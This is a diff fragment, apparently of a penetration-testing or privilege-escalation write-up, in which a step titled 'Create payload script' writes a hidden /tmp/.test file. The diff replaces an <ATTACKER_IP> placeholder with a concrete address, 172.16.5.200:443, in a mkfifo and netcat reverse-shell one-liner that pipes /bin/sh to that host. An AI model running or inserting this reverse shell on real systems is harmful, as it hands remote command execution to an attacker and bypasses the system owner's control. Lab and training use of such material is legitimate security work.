@@ -255,7 +255,7 @@ ls -la /tmp/rootbash
 ```bash
 # 1. Create payload script
 cat > /tmp/.test << 'EOF'
-rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER_IP> 443 > /tmp/f
+rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 172.16.5.200 443 > /tmp/f
 EOF
 chmod +x /tmp/.test
 
